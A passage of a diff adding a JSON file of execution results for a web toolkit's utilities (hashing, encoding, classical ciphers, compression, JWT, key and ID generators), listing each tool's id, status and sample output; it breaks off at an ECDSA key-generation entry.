@@ -1,0 +1,1512 @@
+[
+  {
+    "id": "md5",
+    "status": "executed",
+    "output": "900150983cd24fb0d6963f7d28e17f72"
+  },
+  {
+    "id": "sha256",
+    "status": "executed",
+    "output": "ba7816bf8f01cfea414140de5dae2223b00361a396177a9cb410ff61f20015ad"
+  },
+  {
+    "id": "sha1",
+    "status": "executed",
+    "output": "a9993e364706816aba3e25717850c26c9cd0d89d"
+  },
+  {
+    "id": "sha512",
+    "status": "executed",
+    "output": "ddaf35a193617abacc417349ae20413112e6fa4e89a97ea20a9eeee64b55d39a2192992a274fc1a836ba3c23a3feebbd454d4423643ce80e2a9ac94fa54ca49f"
+  },
+  {
+    "id": "hash-identifier",
+    "status": "executed",
+    "output": "MD5 (95%)\nMD4 (30%)\nNTLM (20%)"
+  },
+  {
+    "id": "hmac-sha256",
+    "status": "executed",
+    "output": "30d93db4544204f51920d142a3d689a36b2249b3473932fb1c102b67ca71cfb4"
+  },
+  {
+    "id": "hmac-md5",
+    "status": "executed",
+    "output": "f70b885b01c8712124171294d7b195d0"
+  },
+  {
+    "id": "hash-verify",
+    "status": "executed",
+    "output": "VALID"
+  },
+  {
+    "id": "crc32",
+    "status": "executed",
+    "output": "352441c2"
+  },
+  {
+    "id": "ntlm-hash",
+    "status": "executed",
+    "output": "E0FBA38268D0EC66EF1CB452D5885E53"
+  },
+  {
+    "id": "sha3",
+    "status": "executed",
+    "output": "b751850b1a57168a5693cd924b6b096e08f621827444f70d884f5d0240d2712e10e116e9192af3c91a7ec57647e3934057340b4cf408d5a56592f8274eec53f0"
+  },
+  {
+    "id": "sha3-256",
+    "status": "executed",
+    "output": "3a985da74fe225b2045c172d6bd390bd855f086e3e9d525b46bfe24511431532"
+  },
+  {
+    "id": "keccak-256",
+    "status": "executed",
+    "output": "4e03657aea45a94fc7d47ba826c8d667c0d1e6e33a64a036ec44f58fa12d6c45"
+  },
+  {
+    "id": "ripemd160",
+    "status": "executed",
+    "output": "8eb208f7e05d987a9b044a8e98c6b087f15a0bfc"
+  },
+  {
+    "id": "blake2b",
+    "status": "executed",
+    "output": "ba80a53f981c4d0d6a2797b69f12f6e94c212f14685ac4b74b12bb6fdbffa2d17d87c5392aab792dc252d5de4533cc9518d38aa8dbf1925ab92386edd4009923"
+  },
+  {
+    "id": "blake2s",
+    "status": "executed",
+    "output": "508c5e8c327c14e2e1a72ba34eeb452f37458b209ed63a294d999b4c86675982"
+  },
+  {
+    "id": "sha224",
+    "status": "executed",
+    "output": "23097d223405d8228642a477bda255b32aadbce4bda0b3f7e36c9da7"
+  },
+  {
+    "id": "sha384",
+    "status": "executed",
+    "output": "cb00753f45a35e8bb5a03d699ac65007272c32ab0eded1631a8b605a43ff5bed8086072ba1e7cc2358baeca134c825a7"
+  },
+  {
+    "id": "sm3",
+    "status": "executed",
+    "output": "66c7f0f462eeedd9d1f2d46bdc10e4e24167c4875cf2f7a2297da02b8f4ba8e0"
+  },
+  {
+    "id": "md4",
+    "status": "executed",
+    "output": "a448017aaf21d8525fc10ae87aa6729d"
+  },
+  {
+    "id": "shake128",
+    "status": "executed",
+    "output": "5881092dd818bf5cf8a3ddb793fbcba74097d5c526a6d35f97b83351940f2cc8"
+  },
+  {
+    "id": "shake256",
+    "status": "executed",
+    "output": "483366601360a8771c6863080cc4114d8db44530f8f1e1ee4f94ea37e78b5739d5a15bef186a5386c75744c0527e1faa9f8726e462a12a4feb06bd8801e751e4"
+  },
+  {
+    "id": "adler32",
+    "status": "executed",
+    "output": "024d0127"
+  },
+  {
+    "id": "crc16",
+    "status": "executed",
+    "output": "514a"
+  },
+  {
+    "id": "blake3",
+    "status": "executed",
+    "output": "6437b3ac38465133ffb63b75273a8db548c558465d79db03fd359c6cd5bd9d85"
+  },
+  {
+    "id": "whirlpool",
+    "status": "executed",
+    "output": "4e2448a4c6f486bb16b6562c73b4020bf3043e3a731bce721ae1b303d97e6d4c7181eebdb6c57e277d0e34957114cbd6c797fc9d95d8b582d225292076d4eef5"
+  },
+  {
+    "id": "xxhash32",
+    "status": "executed",
+    "output": "32d153ff"
+  },
+  {
+    "id": "xxhash64",
+    "status": "executed",
+    "output": "44bc2cf5ad770999"
+  },
+  {
+    "id": "xxhash128",
+    "status": "executed",
+    "output": "06b05ab6733a618578af5f94892f3950"
+  },
+  {
+    "id": "base64-encode",
+    "status": "executed",
+    "output": "SGVsbG8gd29ybGQ="
+  },
+  {
+    "id": "base64-decode",
+    "status": "executed",
+    "output": "Hello"
+  },
+  {
+    "id": "url-encode",
+    "status": "executed",
+    "output": "Hello%20world"
+  },
+  {
+    "id": "url-decode",
+    "status": "executed",
+    "output": "Hello world"
+  },
+  {
+    "id": "hex-encode",
+    "status": "executed",
+    "output": "48 65 6C 6C 6F 20 77 6F 72 6C 64"
+  },
+  {
+    "id": "hex-decode",
+    "status": "executed",
+    "output": "Hello"
+  },
+  {
+    "id": "html-encode",
+    "status": "executed",
+    "output": "Hello world"
+  },
+  {
+    "id": "html-decode",
+    "status": "executed",
+    "output": "<test>"
+  },
+  {
+    "id": "binary-encode",
+    "status": "executed",
+    "output": "01001000 01100101 01101100 01101100 01101111 00100000 01110111 01101111 01110010 01101100 01100100"
+  },
+  {
+    "id": "binary-decode",
+    "status": "executed",
+    "output": "Hi"
+  },
+  {
+    "id": "ascii-encode",
+    "status": "executed",
+    "output": "72 101 108 108 111 32 119 111 114 108 100"
+  },
+  {
+    "id": "ascii-decode",
+    "status": "executed",
+    "output": "Hi"
+  },
+  {
+    "id": "morse-code-encode",
+    "status": "executed",
+    "output": "- -.-- .--. . / .... . .-.. .-.. --- / - --- / --. . - / .-.-.- .-.-.- .-.-.- .-.-.- / .-.-.- / .-.-.- -....- .-.-.- .-.-.- / .-.-.- -....- .-.-.- .-.-.- / -....- -....- -....-"
+  },
+  {
+    "id": "morse-code-decode",
+    "status": "executed",
+    "output": "HI"
+  },
+  {
+    "id": "base32-encode",
+    "status": "executed",
+    "output": "JBSWY3DPEB3W64TMMQ======"
+  },
+  {
+    "id": "base32-decode",
+    "status": "executed",
+    "output": "Hi"
+  },
+  {
+    "id": "decimal-encode",
+    "status": "executed",
+    "output": "72 101 108 108 111 32 119 111 114 108 100"
+  },
+  {
+    "id": "decimal-decode",
+    "status": "executed",
+    "output": "Hi"
+  },
+  {
+    "id": "octal-encode",
+    "status": "executed",
+    "output": "110 145 154 154 157 40 167 157 162 154 144"
+  },
+  {
+    "id": "octal-decode",
+    "status": "executed",
+    "output": "Hi"
+  },
+  {
+    "id": "base-n-encode",
+    "status": "executed",
+    "output": "FF"
+  },
+  {
+    "id": "base-n-decode",
+    "status": "executed",
+    "output": "255"
+  },
+  {
+    "id": "base85-encode",
+    "status": "executed",
+    "output": "87cURD]j7BEbo7"
+  },
+  {
+    "id": "base85-decode",
+    "status": "executed",
+    "output": "Hello"
+  },
+  {
+    "id": "base36-encode",
+    "status": "executed",
+    "output": "AZW5BZ2XP6XR4CPK4"
+  },
+  {
+    "id": "base36-decode",
+    "status": "executed",
+    "output": "�������"
+  },
+  {
+    "id": "base58check-encode",
+    "status": "executed",
+    "output": "32UWxgjUJd9s6KywDtjJL"
+  },
+  {
+    "id": "base58check-decode",
+    "status": "executed",
+    "output": "hello world"
+  },
+  {
+    "id": "brainfuck-decode",
+    "status": "executed",
+    "output": "A"
+  },
+  {
+    "id": "brainfuck-encode",
+    "status": "executed",
+    "output": ">+++++++[<++++++++++>-]<++.>++[<++++++++++>-]<+++++++++.+++++++..+++.>+++++++[<---------->-]<---------.>++++++++[<++++++++++>-]<+++++++.--------.+++.------.--------."
+  },
+  {
+    "id": "unicode-normalize",
+    "status": "executed",
+    "output": "Hello world"
+  },
+  {
+    "id": "unicode-encode",
+    "status": "executed",
+    "output": "U+0048 U+0065 U+006C U+006C U+006F U+0020 U+0077 U+006F U+0072 U+006C U+0064"
+  },
+  {
+    "id": "unicode-decode",
+    "status": "executed",
+    "output": "Hi"
+  },
+  {
+    "id": "uuencode",
+    "status": "executed",
+    "output": "begin 644 data\n+2&5L;&\\@=V]R;&0`\n`\nend"
+  },
+  {
+    "id": "uudecode",
+    "status": "executed",
+    "output": "Cat"
+  },
+  {
+    "id": "quoted-printable-encode",
+    "status": "executed",
+    "output": "Hello world"
+  },
+  {
+    "id": "quoted-printable-decode",
+    "status": "executed",
+    "output": "hello world"
+  },
+  {
+    "id": "base64-image-viewer",
+    "status": "executed",
+    "output": "data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAQAAAC1HAwCAAAAC0lEQVR42mP8/x8AAwMCAO+a7S8AAAAASUVORK5CYII="
+  },
+  {
+    "id": "image-to-base64",
+    "status": "executed",
+    "output": "iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAQAAAC1HAwCAAAAC0lEQVR42mP8/x8AAwMCAO+a7S8AAAAASUVORK5CYII="
+  },
+  {
+    "id": "hex-to-bytes",
+    "status": "executed",
+    "output": "bytes"
+  },
+  {
+    "id": "utf8-to-bytes",
+    "status": "executed",
+    "output": "bytes"
+  },
+  {
+    "id": "bytes-to-hex",
+    "status": "executed",
+    "output": "4869"
+  },
+  {
+    "id": "bytes-to-base64",
+    "status": "executed",
+    "output": "SGk="
+  },
+  {
+    "id": "bytes-to-utf8",
+    "status": "executed",
+    "output": "Hi"
+  },
+  {
+    "id": "caesar-cipher",
+    "status": "executed",
+    "output": "Khoor zruog"
+  },
+  {
+    "id": "rot-cipher",
+    "status": "executed",
+    "output": "Uryyb jbeyq"
+  },
+  {
+    "id": "atbash-cipher",
+    "status": "executed",
+    "output": "Svool dliow"
+  },
+  {
+    "id": "vigenere-encrypt",
+    "status": "executed",
+    "output": "Rijvs uyvjn"
+  },
+  {
+    "id": "vigenere-decrypt",
+    "status": "executed",
+    "output": "Xanbk yennt"
+  },
+  {
+    "id": "rail-fence-encrypt",
+    "status": "executed",
+    "output": "Horel ollwd"
+  },
+  {
+    "id": "rail-fence-decrypt",
+    "status": "executed",
+    "output": "Hlroe lwlod"
+  },
+  {
+    "id": "columnar-transposition-encrypt",
+    "status": "executed",
+    "output": "eoodHlwll r"
+  },
+  {
+    "id": "columnar-transposition-decrypt",
+    "status": "executed",
+    "output": "oHr elwldol"
+  },
+  {
+    "id": "xor-cipher",
+    "status": "executed",
+    "output": "\u0003 5'*y<*+'!"
+  },
+  {
+    "id": "playfair-encrypt",
+    "status": "executed",
+    "output": "DBNVMIZMQMGV"
+  },
+  {
+    "id": "playfair-decrypt",
+    "status": "executed",
+    "output": "YOLHTZVGGAKUPFLPCWNLNZUMC"
+  },
+  {
+    "id": "aes-encrypt",
+    "status": "executed",
+    "output": "72727e881edcfd0100a718687909b565b2b504309a2e16467a1d16c4c6785880"
+  },
+  {
+    "id": "aes-decrypt",
+    "status": "executed",
+    "output": "0123456789abcdef"
+  },
+  {
+    "id": "des-encrypt",
+    "status": "executed",
+    "output": "96d0028878d58c898e250d5f4c76644b"
+  },
+  {
+    "id": "des-decrypt",
+    "status": "executed",
+    "output": "12345678"
+  },
+  {
+    "id": "rc4-encrypt",
+    "status": "executed",
+    "output": "U2FsdGVkX192deHpIqY/1+MIn2BA7cLp+Uhg"
+  },
+  {
+    "id": "rc4-decrypt",
+    "status": "executed",
+    "output": "Hello world"
+  },
+  {
+    "id": "caesar-brute-force",
+    "status": "executed",
+    "output": "ROT 1: Gdkkn vnqkc\nROT 2: Fcjjm umpjb\nROT 3: Ebiil tloia\nROT 4: Dahhk sknhz\nROT 5: Czggj rjmgy\nROT 6: Byffi qilfx\nROT 7: Axeeh phkew\nROT 8: Zwddg ogjdv\nROT 9: Yvccf nficu\nROT10: Xubbe mehbt\nROT11: Wtaad ldgas\nROT12: Vszzc kcfzr\nROT13: Uryyb jbeyq\nROT14: Tqxxa iadxp\nROT15: Spwwz hzcwo\nROT16: Rovvy gybvn\nROT17: Qnuux fxaum\nROT18: Pmttw ewztl\nROT19: Olssv dvysk\nROT20: Nkrru cuxrj\nROT21: Mjqqt btwqi\nR"
+  },
+  {
+    "id": "xor-brute-force",
+    "status": "executed",
+    "output": "0x00: Hello\n0x20: hELLO\n0x04: Lahhk\n0x09: Aleef\n0x0D: Ehaab\n0x24: lAHHK\n0x29: aLEEF\n0x2D: eHAAB\n0x01: Idmmn\n0x03: Kfool"
+  },
+  {
+    "id": "frequency-analysis",
+    "status": "executed",
+    "output": "Total: 10\nLetter,Count,Freq%\nL,3,30.0\nO,2,20.0\nH,1,10.0\nE,1,10.0\nW,1,10.0\nR,1,10.0\nD,1,10.0"
+  },
+  {
+    "id": "vigenere-analyzer",
+    "status": "executed",
+    "output": "Length,IC,Confidence%\n9,1.444,86\n1,2.229,75\n5,1.176,72\n7,0.990,63\n2,3.059,34\n10,0.000,14\n11,0.000,14\n8,4.767,0\n3,5.909,0\n4,6.500,0"
+  },
+  {
+    "id": "polybius-encode",
+    "status": "executed",
+    "output": "23 15 31 31 34  52 34 42 31 14"
+  },
+  {
+    "id": "polybius-decode",
+    "status": "executed",
+    "output": "HI"
+  },
+  {
+    "id": "hill-cipher-encrypt",
+    "status": "executed",
+    "output": "HIAT"
+  },
+  {
+    "id": "hill-cipher-decrypt",
+    "status": "executed",
+    "output": ".E2P"
+  },
+  {
+    "id": "a1z26-encode",
+    "status": "executed",
+    "output": "20 25 16 5 8 5 12 12 15 20 15 7 5 20 8 5 1 2 1 2 1 5"
+  },
+  {
+    "id": "a1z26-decode",
+    "status": "executed",
+    "output": "HI"
+  },
+  {
+    "id": "gzip-compress",
+    "status": "executed",
+    "output": "H4sIAAAAAAAACvNIzcnJVyjPL8pJAQBSntaLCwAAAA=="
+  },
+  {
+    "id": "gzip-decompress",
+    "status": "executed",
+    "output": "Hello world"
+  },
+  {
+    "id": "zlib-deflate",
+    "status": "executed",
+    "output": "eJzzSM3JyVcozy/KSQEAGKsEPQ=="
+  },
+  {
+    "id": "zlib-inflate",
+    "status": "executed",
+    "output": "Hello world"
+  },
+  {
+    "id": "lz-compress",
+    "status": "executed",
+    "output": "AAABAABlAGwAbABvACAAdwBvAHIAbABk"
+  },
+  {
+    "id": "lz-decompress",
+    "status": "executed",
+    "output": "\u0000\u0000\u0000ello world"
+  },
+  {
+    "id": "raw-deflate",
+    "status": "executed",
+    "output": "80jNyclXKM8vykkBAA=="
+  },
+  {
+    "id": "raw-inflate",
+    "status": "executed",
+    "output": "Hello world"
+  },
+  {
+    "id": "brotli-compress",
+    "status": "executed",
+    "output": "CwWASGVsbG8gd29ybGQD"
+  },
+  {
+    "id": "brotli-decompress",
+    "status": "executed",
+    "output": "Hello world"
+  },
+  {
+    "id": "jwt-decode",
+    "status": "executed",
+    "output": "{\n  \"header\": {\n    \"alg\": \"HS256\"\n  },\n  \"payload\": {\n    \"sub\": \"123\"\n  },\n  \"signature\": \"c2ln\"\n}"
+  },
+  {
+    "id": "jwt-encode",
+    "status": "needs-fixture",
+    "reason": "custom interface"
+  },
+  {
+    "id": "jwt-interactive",
+    "status": "needs-fixture",
+    "reason": "custom interface"
+  },
+  {
+    "id": "jwt-rs256-verify",
+    "status": "executed",
+    "output": "SIGNATURE VALID\n\n\nPayload:\n{\n  \"sub\": \"fixture\"\n}"
+  },
+  {
+    "id": "jwt-es256-verify",
+    "status": "executed",
+    "output": "  SIGNATURE VALID\n\n\nPayload:\n{\n  \"sub\": \"fixture\"\n}"
+  },
+  {
+    "id": "jwk-to-pem",
+    "status": "executed",
+    "output": "JWK → PEM Conversion\n\nKey Type: RSA\nKey Usage: Public\nAlgorithm: RS256\n\n-----BEGIN PUBLIC KEY-----\nMIIBIjANBgkqhkiG9w0BAQEFAAOCAQ8AMIIBCgKCAQEA0C1yK+kYEFUvHs5ixoGE\nNSo5U+NGzePY+zKYrfRawlYHLzbSauTw/R4WksIMgAdTmpiAp+evrsj870RrD/bG\n/zss3U8dDxu4+h1TzreW//IKjGslSyVJwrsHDH3iGrvAkP/PFF4Ux9no23gBPDVO\nSIkuLRjFerMqoCBWSNNBlrZy4MIquCT1DK/N2R5qIFsOTWdXXFOOZ/go2uuJNAGc\nZiDSLqhS4cqAadpGE7yCxFHm9fICsG0CaT9KtyyXS"
+  },
+  {
+    "id": "pem-to-jwk",
+    "status": "executed",
+    "output": "PEM → JWK Conversion\n\nKey Type: RSA\nKey Usage: Public\n\nJWK:\n{\n  \"key_ops\": [\n    \"verify\"\n  ],\n  \"ext\": true,\n  \"alg\": \"RS256\",\n  \"kty\": \"RSA\",\n  \"n\": \"0C1yK-kYEFUvHs5ixoGENSo5U-NGzePY-zKYrfRawlYHLzbSauTw_R4WksIMgAdTmpiAp-evrsj870RrD_bG_zss3U8dDxu4-h1TzreW__IKjGslSyVJwrsHDH3iGrvAkP_PFF4Ux9no23gBPDVOSIkuLRjFerMqoCBWSNNBlrZy4MIquCT1DK_N2R5qIFsOTWdXXFOOZ_go2uuJNAGcZiDSLqhS4cqAadpGE7yCxFHm9fICsG0CaT9K"
+  },
+  {
+    "id": "json-to-yaml",
+    "status": "executed",
+    "output": "name: Alice\nage: 30\n"
+  },
+  {
+    "id": "yaml-to-json",
+    "status": "executed",
+    "output": "{\n  \"name\": \"Alice\",\n  \"age\": 30\n}"
+  },
+  {
+    "id": "json-to-xml",
+    "status": "executed",
+    "output": "<name>Alice</name>\n"
+  },
+  {
+    "id": "xml-to-json",
+    "status": "executed",
+    "output": "{\n  \"root\": {\n    \"name\": \"Alice\"\n  }\n}"
+  },
+  {
+    "id": "json-to-csv",
+    "status": "executed",
+    "output": "\"name\",\"age\"\r\n\"Alice\",\"30\""
+  },
+  {
+    "id": "csv-to-json",
+    "status": "executed",
+    "output": "[\n  {\n    \"name\": \"Alice\",\n    \"age\": 30\n  }\n]"
+  },
+  {
+    "id": "toml-to-json",
+    "status": "executed",
+    "output": "{}"
+  },
+  {
+    "id": "json-formatter",
+    "status": "executed",
+    "output": "{\n  \"name\": \"Alice\"\n}"
+  },
+  {
+    "id": "json-validator",
+    "status": "executed",
+    "output": "{\n  \"name\": \"Alice\"\n}"
+  },
+  {
+    "id": "json-to-typescript",
+    "status": "executed",
+    "output": "interface Root {\n  name: string;\n}\n"
+  },
+  {
+    "id": "json-escape",
+    "status": "executed",
+    "output": "Hello world"
+  },
+  {
+    "id": "xml-format",
+    "status": "executed",
+    "output": "<root>\n  <name>Alice</name>\n  </root>"
+  },
+  {
+    "id": "data-type-detect",
+    "status": "executed",
+    "output": "No specific data format detected.\n\nThe input appears to be plain text."
+  },
+  {
+    "id": "password-generator",
+    "status": "executed",
+    "output": "GENERATED PASSWORD\n  <%X>]s?)s+iJJ*w4\n\nMETRICS SUMMARY\n  Length:             16 characters\n  Character Pool:     88 characters\n  Theoretical Pool:   103.4 bits\n  Shannon Entropy:    60 bits (3.75 bits/char)\n  Strength Grade:     Very Strong\n\nCHARACTER COMPOSITION\n  Lowercase (a-z):    4 (25%)\n  Uppercase (A-Z):    3 (19%)\n  Numbers (0-9):      1 (6%)\n  Symbols:            8 (50%)\n  Unique Characte"
+  },
+  {
+    "id": "uuid-generator",
+    "status": "executed",
+    "output": "UUID GENERATION & ANATOMY REPORT\n\nPRIMARY UUID\n  Standard:   a03cb9da-8c67-418f-be21-e47a414998e0\n  Compact:    a03cb9da8c67418fbe21e47a414998e0\n  Braced:     {a03cb9da-8c67-418f-be21-e47a414998e0}\n  URN:        urn:uuid:a03cb9da-8c67-418f-be21-e47a414998e0\n  Base64URL:  oDy52oxnQY--IeR6QUmY4A\n\nSPECIFICATION & METADATA\n  Version:    V4 (Cryptographically Random)\n  Standard:   RFC 4122\n  Variant:  "
+  },
+  {
+    "id": "qr-encode",
+    "status": "needs-fixture",
+    "reason": "browser required"
+  },
+  {
+    "id": "entropy-calculator",
+    "status": "executed",
+    "output": "SHANNON ENTROPY & INFORMATION THEORY REPORT\n\nINFORMATION METRICS\n  Shannon Entropy H(X):  2.8454 bits/symbol\n  Max Theoretical H_max: 3.0000 bits/symbol\n  Metric Efficiency:     94.8% of maximum potential\n  Redundancy:            5.2% compressible redundancy\n  Total Information:     31.3 bits\n\nSHANNON COMPRESSION LOWER BOUND\n  Raw Input Size:        11 bytes (11 chars)\n  Theoretical Min Size:  4 b"
+  },
+  {
+    "id": "random-key-generator",
+    "status": "executed",
+    "output": "CRYPTOGRAPHIC KEY GENERATION REPORT\n\nGENERATED SECRET KEY\n  Format:      HEX\n  Secret Key:  86ff1715f5a6738a528e8cc9e905e2e10cb446b3bd2e74fc71dc94a4fe953505\n\nCRYPTOGRAPHIC SPECIFICATIONS\n  Entropy:     256 bits of CSPRNG randomness\n  Byte Length: 32 bytes (256 bits)\n  Char Length: 64 characters\n  Tier:        [ENTERPRISE (256-BIT)]\n  Standard:    Equivalent to AES-256 / SHA-256. Industry gold stan"
+  },
+  {
+    "id": "password-strength",
+    "status": "executed",
+    "output": "PASSWORD STRENGTH AUDIT\n\nSUMMARY\n  Score:        72/100\n  Grade:        Moderate\n  Entropy:      63.1 bits\n  Pool Size:    85 characters\n  Length:       11 characters\n\nESTIMATED CRACK TIMES\n  Online Throttled:            1.6B years (100 guesses/sec)\n  Online Fast:                 156.7M years (1,000 guesses/sec)\n  Offline Fast GPU:            2 years (100B hashes/sec)\n  Offline Slow KDF:          "
+  },
+  {
+    "id": "slug-generator",
+    "status": "executed",
+    "output": "GENERATED SLUG\n  hello-world\n\nSEO METRICS & ANALYSIS\n  Length:             11 characters\n  Word Count:         2 words\n  Separators:         1 ('-')\n  SEO Length Health:  Good (85/100)\n  Stop Words Filter:  Disabled\n\nSLUG STYLE VARIANTS\n  Kebab Case (Hyphen):         hello-world\n  Snake Case (Underscore):     hello_world\n  Dot Case (Period):           hello.world\n  CamelCase:                   hel"
+  },
+  {
+    "id": "lorem-ipsum",
+    "status": "executed",
+    "output": "GENERATED LOREM IPSUM (3 PARAGRAPHS)\nLorem ipsum dolor sit amet, consectetur adipiscing elit, sed do eiusmod tempor incididunt ut labore et dolore magna aliqua. Ut enim ad minim veniam, quis nostrud exercitation ullamco laboris nisi ut aliquip ex ea commodo consequat. Duis aute irure dolor in reprehenderit in voluptate velit esse cillum dolore eu fugiat nulla pariatur. Excepteur sint occaecat cupi"
+  },
+  {
+    "id": "totp-generator",
+    "status": "executed",
+    "output": "CURRENT TOTP CODE\n  482 912  (14s remaining in current cycle)\n\nTOKEN METRICS & SPECIFICATIONS\n  Digits:             6 digits\n  Period (Interval):  30 seconds\n  Algorithm:          HMAC-SHA-1\n  Time Counter (T):   59882665\n  Secret Key:         HELLOWORLD (48 bits)\n  Issuer / Account:   Keyora (user@example.com)\n\nCLOCK SKEW & DRIFT MATRIX\n  Previous Window (T-1):     329 629 [Valid: 14:12:00 - 14:1"
+  },
+  {
+    "id": "fake-data-generator",
+    "status": "executed",
+    "output": "SYNTHETIC DATASET REPORT\n\nSUMMARY\n  Data Mode:       PERSON\n  Record Count:    5\n  Payload Size:    5.3 KB\n  Generated At:    2026-12-05T14:12:46.380Z\n\n\n\nDATA RECORDS\n  [01]  Dr. Sarah Hill | sarah.hill68@keyora.dev | (846) 358-8860 | Miami, FL | Pulse Labs\n  [02]  Prof. Liam Scott | liam.scott56@techpulse.io | (841) 567-2206 | London, UK | Synapse Security\n  [03]  Prof. Eric Thompson | eric.thomp"
+  },
+  {
+    "id": "barcode-generator",
+    "status": "executed",
+    "output": "BARCODE SYMBOLOGY REPORT\nSymbology: Code 128 (Subset B) (ISO/IEC 15417)\nPayload: Keyora-2026\nHuman-Readable Text: Keyora-2026\nExecution Time: 0.43 ms\n\nCHECK DIGIT MATHEMATICAL AUDIT\nAlgorithm: Modulo 103 Weighted Sum\nFormula: (StartVal + Sum(Pos_i * Val_i)) % 103\nComputed Check Digit: 100\nSupplied Check Digit: 100\nValidation Status: VALID\nCalculation Steps:\n  Start Code B Value = 104\n  Pos 1: 'K' "
+  },
+  {
+    "id": "api-key-generator",
+    "status": "executed",
+    "output": "API KEY & SECRET TOKEN REPORT\n\nSUMMARY\n  Primary Key:         sk_live_wlyU3FfGE8RGTQMTS5m4xcJd\n  Masked Preview:      sk_live_••••••••••••••••xcJd\n  Storage SHA-256:     2f6a6ef5a05ba353e6e909c578baeee748e52731b6fb79af098a414fd4783542\n  Format Architecture: PREFIXED\n  Total Entropy:       190.5 bits (Enterprise Military-Grade)\n  Quantity Generated:  1\n\n\n\nSECURITY COMPLIANCE GUIDELINES\n  Storage St"
+  },
+  {
+    "id": "cuid2-generator",
+    "status": "executed",
+    "output": "CUID2 IDENTIFIER SPECIFICATION REPORT\n\nSUMMARY\n  Primary ID:          esoeq3in2nomvklucnvgktcw\n  Length:              24 characters\n  Generated Quantity:  1\n  Entropy:             123.6 bits\n  State Space:         1.62 x 10^37\n  50% Collision Point: 4.74 x 10^18 IDs\n\n\n\nCUID2 hashes its time, counter, fingerprint and entropy. These cannot be decoded from the ID.\nINTEGRATION\n  TypeScript / Node:   i"
+  },
+  {
+    "id": "snowflake-id-generator",
+    "status": "executed",
+    "output": "SNOWFLAKE 64-BIT DISTRIBUTED ID REPORT\n\nSUMMARY\n  Primary ID:          2129217419410018304\n  Epoch Standard:      Twitter Snowflake (1288834974657 ms)\n  Datacenter ID:       1 (5 bits, 0–31)\n  Worker ID:           1 (5 bits, 0–31)\n  Extracted UTC Time:  2026-12-05T14:12:46.391Z\n  Sequence Position:   #0 (12 bits, 0–4095)\n\n\n\n64-BIT BINARY DECOMPOSITION\n  Binary (64b):        00011101100011000111111"
+  },
+  {
+    "id": "bcrypt-hash",
+    "status": "executed",
+    "output": "$2b$10$Le4EWWM67N2CNkAa64esJeTNMUSzTZ5eulngZ8jdqS4r0CLk3ssbC"
+  },
+  {
+    "id": "bcrypt-verify",
+    "status": "executed",
+    "output": "VALID"
+  },
+  {
+    "id": "pbkdf2",
+    "status": "executed",
+    "output": "{\n  \"algorithm\": \"PBKDF2\",\n  \"hash\": \"SHA-256\",\n  \"salt\": \"1bce55fb2d2d69ed62ccc4ceb6f15b82\",\n  \"saltEncoding\": \"utf8\",\n  \"iterations\": 100000,\n  \"keyLength\": 32,\n  \"derivedKey\": \"3364a7585e997679dca5b481500daa80bcf6a0aa05adf29a82ac920b985d876e\",\n  \"encoding\": \"hex\"\n}"
+  },
+  {
+    "id": "argon2",
+    "status": "executed",
+    "output": "{\n  \"algorithm\": \"Argon2id\",\n  \"version\": 19,\n  \"salt\": \"0b93cb39552a0c61f6bf834f33c5536c\",\n  \"saltEncoding\": \"utf8\",\n  \"iterations\": 3,\n  \"memoryKiB\": 4096,\n  \"parallelism\": 1,\n  \"keyLength\": 32,\n  \"derivedKey\": \"eedaa04d639f815e8cd4b35bc9b27fbfcd72b76da8795705975a0ec9a69c5047\",\n  \"encoding\": \"hex\"\n}"
+  },
+  {
+    "id": "scrypt",
+    "status": "executed",
+    "output": "{\n  \"algorithm\": \"scrypt\",\n  \"salt\": \"66e92b8159d591965e9367dfa256b4c1\",\n  \"saltEncoding\": \"utf8\",\n  \"N\": 16384,\n  \"r\": 8,\n  \"p\": 1,\n  \"keyLength\": 32,\n  \"derivedKey\": \"ca117ba07a466a5b836463b6dbc95903a801076269f0905a639a055b0db4d6ae\",\n  \"encoding\": \"hex\"\n}"
+  },
+  {
+    "id": "rsa-keygen",
+    "status": "executed",
+    "output": "=== RSA 2048-bit Key Pair ===\n\nPUBLIC KEY:\n-----BEGIN PUBLIC KEY-----\nMIIBIjANBgkqhkiG9w0BAQEFAAOCAQ8AMIIBCgKCAQEApfwgLz+ol9JZXFS/AkpH\nvz/7BvrUk4K5CTyUiQ3waLAk6s61/iT8MQ2OScVIKQwJwFWTqaMS1RBhmwEDpt4P\n9nowUN5iu3eZDcpqzFo3J2LXO1cP75in5f6JAj6sd+oFaDBUB86pzxepZ6jKVLRl\nr8JrUfi6Mbe0cYDMo24IaoqKfIyeLxNXw3Pbm1SZ79PvuSor9JG8dxz8wLfKLe0W\nvKJlPkdWe/rCU44jViT86i1OS8Y4tC20ExhbxinKrVo+AX2oFkSTZl3aAWwuwQfv\n9RCOH"
+  },
+  {
+    "id": "rsa-encrypt",
+    "status": "executed",
+    "output": "JF78tkyCTsO+eI9gRBzODgIjfcUwdXFq/wj2IAAZ1Tq3lpXpMFqYHjj6vDb9Rd3UG7L3v2fwWY4PG7WFa4hoyN1POMXhK4EN/MduXwzbfga9Vqn12QYfx3ui91ff9iM0noWuFMqI3TBYewNP6XKih2W5+ZsGMiToAWYdYt41rg0BlnA9nAfpa1GnHf+77uXFLHPKlJCgOubf2YAiyz7Ajf7TrTQaoJiyT+C6W+KhvlF7qf+9XQHO1yMna0o4IdyIV/0NHVhU4yRF63BZqmOI3EPZbnRA0QHU5Nf4MQ6MlaZzqjaj03Znpx/L7VcMYnuWd7YRhpwQLIF7hAuJmtL+eg=="
+  },
+  {
+    "id": "rsa-decrypt",
+    "status": "executed",
+    "output": "Hello world"
+  },
+  {
+    "id": "rsa-sign",
+    "status": "executed",
+    "output": "zUQSEuXlFUBkAIGZpFU0ordS7TkibO+o4LjPuxiNu/02pZ7JvGaBJP7bxayjKYA+gAgb4Aovbd8Jn9ENIzfDbXERsDJilMci22+dDPKKAKb1dexpSYpi5vVRBLpdtotCsZvwnXDKzEntmQ7ze12YjzVfzpabLOvgRpRaCCQezzSMVwzsNDlYCkoXy0y3LD76FvyXNCTWzhMCZqe0TpN7Q9MSDR3iOKKIcMVZGNMvcNdFJUHAJqBj3+tsfB1jK72UUqnQRmk9jsJnGiNrg7yn6L8m3dLsuMdUmAL1xJfbSTO6n9qUsWXz4QnmykQy+mnPyQ3rKXHhOzUo1uX47pO5ag=="
+  },
+  {
+    "id": "rsa-verify",
+    "status": "executed",
+    "output": "  Signature is VALID"
+  },
+  {
+    "id": "ecdsa-keygen",
